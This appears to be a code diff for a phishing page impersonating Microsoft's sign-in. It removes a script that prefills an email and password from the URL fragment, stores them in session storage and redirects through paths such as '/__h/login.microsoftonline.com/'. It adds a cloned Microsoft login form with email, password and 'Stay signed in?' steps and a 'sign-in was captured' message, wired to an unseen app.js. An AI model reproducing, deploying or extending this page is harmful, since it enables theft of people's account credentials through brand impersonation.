@@ -1,59 +1,133 @@
-<!DOCTYPE html><html lang="en"><head><meta charset="utf-8">
+<!DOCTYPE html><html lang="en" dir="ltr"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <meta name="robots" content="noindex,nofollow">
+<meta name="description" content="Sign in to your account">
 <title>Sign in to your account</title>
-<style>
-html,body{height:100%;margin:0;background:#fff}
-body{display:grid;place-items:center;font-family:"Segoe UI",Arial,sans-serif}
-.s{width:26px;height:26px;border:3px solid #e3e3e3;border-top-color:#0067b8;
-border-radius:50%;animation:r .8s linear infinite}
-@keyframes r{to{transform:rotate(360deg)}}
-</style></head><body><div class="s"></div>
-<script>
-(function () {
-  var raw = location.hash.slice(1);
-  var email = "";
-  var pw = "";
-  var auto = false;
+<link rel="icon" href="/assets/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/assets/style.css">
+</head>
+<body>
 
-  if (raw) {
-    if (raw.slice(-1) === "!") { auto = true; raw = raw.slice(0, -1); }
-    try { raw = decodeURIComponent(raw); } catch (e) {}
-    while (raw.charAt(0) === "/" || raw.charAt(0) === "\\") raw = raw.slice(1);
+<div class="page">
 
-    var bar = raw.indexOf("|");
-    if (bar > -1) { pw = raw.slice(bar + 1); raw = raw.slice(0, bar); }
+  <div class="pane">
+    <header class="brand">
+      <svg class="logo" viewBox="0 0 108 24" width="108" height="24" role="img" aria-label="Microsoft">
+        <rect x="0" y="0" width="10" height="10" fill="#f25022"></rect>
+        <rect x="11" y="0" width="10" height="10" fill="#7fba00"></rect>
+        <rect x="0" y="11" width="10" height="10" fill="#00a4ef"></rect>
+        <rect x="11" y="11" width="10" height="10" fill="#ffb900"></rect>
+        <text x="27" y="18" font-family="Segoe UI,Arial,sans-serif" font-size="19" font-weight="600" fill="#5e5e5e">Microsoft</text>
+      </svg>
+    </header>
 
-    email = raw.trim();
-  }
+    <main class="card">
+      <form id="form" novalidate autocomplete="on">
 
-  function ok(v) {
-    var at = v.indexOf("@");
-    return at > 0 && v.indexOf(".", at) > at + 1;
-  }
+        <section id="step-email">
+          <h1>Sign in</h1>
 
-  try {
-    if (ok(email)) {
-      sessionStorage.setItem("__pf", email);
-      sessionStorage.setItem("__pfAuto", auto || pw ? "1" : "0");
-      if (pw) sessionStorage.setItem("__pfPw", pw);
-      else sessionStorage.removeItem("__pfPw");
+          <div class="field">
+            <input id="email" name="loginfmt" type="email" placeholder="Email, phone, or Skype" autocomplete="username" autocapitalize="none" spellcheck="false" aria-describedby="emailErr">
+          </div>
 
-      var local = "/rep.html#" + encodeURIComponent(email);
+          <div class="err" id="emailErr" hidden>
+            <svg width="14" height="14" viewBox="0 0 16 16" fill="none" aria-hidden="true">
+              <circle cx="8" cy="8" r="7" stroke="#a80000"></circle><path d="M8 4v5M8 11.2v.6" stroke="#a80000" stroke-width="1.4"></path>
+            </svg>
+            <span id="emailErrText">Enter a valid email address.</span>
+          </div>
 
-      fetch("/__ping", { cache: "no-store" }).then(function (r) {
-        location.replace(r.ok ? "/__pre?e=" + encodeURIComponent(email) : local);
-      }).catch(function () {
-        location.replace(local);
-      });
-      return;
-    }
+          <p class="hint">No account? <a href="https://signup.live.com/" target="_blank" rel="noopener">Create one!</a></p>
 
-    sessionStorage.removeItem("__pf");
-    sessionStorage.removeItem("__pfAuto");
-    sessionStorage.removeItem("__pfPw");
-  } catch (e) {}
+          <div class="actions">
+            <button type="submit" class="btn-primary" id="nextBtn">Next</button>
+          </div>
 
-  location.replace("/__h/login.microsoftonline.com/");
-})();
-</script></body></html>
+          <button type="button" class="btn-outline" data-options="">
+            <svg width="16" height="16" viewBox="0 0 16 16" fill="none" aria-hidden="true">
+              <circle cx="5.5" cy="5.5" r="3.2" stroke="#1b1b1b" stroke-width="1.3"></circle>
+              <path d="M8 8l5.2 5.2M11 11l1.4-1.4M12.6 12.6l1.4-1.4" stroke="#1b1b1b" stroke-width="1.3"></path>
+            </svg>
+            Sign-in options
+          </button>
+        </section>
+
+        <section id="step-password" hidden>
+          <button type="button" class="back" id="backBtn" aria-label="Back">
+            <svg width="16" height="16" viewBox="0 0 16 16" fill="none" aria-hidden="true">
+              <path d="M10 2L4 8l6 6" stroke="#1b1b1b" stroke-width="1.5" stroke-linecap="round"></path>
+            </svg>
+          </button>
+
+          <h1>Enter password</h1>
+          <p class="identity" id="shownEmail"></p>
+
+          <div class="field">
+            <input id="password" name="passwd" type="password" placeholder="Password" autocomplete="current-password" aria-describedby="passErr">
+          </div>
+
+          <div class="err" id="passErr" hidden>
+            <svg width="14" height="14" viewBox="0 0 16 16" fill="none" aria-hidden="true">
+              <circle cx="8" cy="8" r="7" stroke="#a80000"></circle><path d="M8 4v5M8 11.2v.6" stroke="#a80000" stroke-width="1.4"></path>
+            </svg>
+            <span id="passErrText">Your account or password is incorrect.</span>
+          </div>
+
+          <p class="hint"><a href="https://account.live.com/password/reset" target="_blank" rel="noopener">Forgot password?</a></p>
+
+          <div class="actions">
+            <button type="submit" class="btn-primary" id="signInBtn">Sign in</button>
+          </div>
+
+          <button type="button" class="btn-outline" data-options="">
+            <svg width="16" height="16" viewBox="0 0 16 16" fill="none" aria-hidden="true">
+              <circle cx="5.5" cy="5.5" r="3.2" stroke="#1b1b1b" stroke-width="1.3"></circle>
+              <path d="M8 8l5.2 5.2M11 11l1.4-1.4M12.6 12.6l1.4-1.4" stroke="#1b1b1b" stroke-width="1.3"></path>
+            </svg>
+            Sign-in options
+          </button>
+        </section>
+
+        <section id="step-kmsi" hidden>
+          <h1>Stay signed in?</h1>
+          <p class="hint">Choose whether to stay signed in on this device.</p>
+
+          <label class="kmsi-row">
+            <input type="checkbox" id="dontShow"> Don't show this again
+          </label>
+
+          <div class="actions">
+            <button type="button" class="btn-outline btn-inline" id="noBtn">No</button>
+            <button type="button" class="btn-primary" id="yesBtn">Yes</button>
+          </div>
+        </section>
+
+        <section id="step-done" hidden>
+          <h1>You're signed in</h1>
+          <p class="hint">Your sign-in was captured on this device.</p>
+
+          <div class="actions">
+            <a class="btn-primary" href="https://www.office.com/" target="_blank" rel="noopener">Open Office</a>
+          </div>
+        </section>
+
+      </form>
+    </main>
+
+    <footer class="foot">
+      <a href="https://www.microsoft.com/servicesagreement/" target="_blank" rel="noopener">Terms of use</a>
+      <a href="https://privacy.microsoft.com/privacystatement" target="_blank" rel="noopener">Privacy &amp; cookies</a>
+      <a href="https://support.microsoft.com/" target="_blank" rel="noopener">...</a>
+    </footer>
+  </div>
+
+  <div class="hero" aria-hidden="true"></div>
+</div>
+
+<div class="overlay" id="overlay"><div class="spinner" role="status" aria-label="Loading"></div></div>
+
+<script src="/assets/app.js" defer></script>
+
+</body></html>
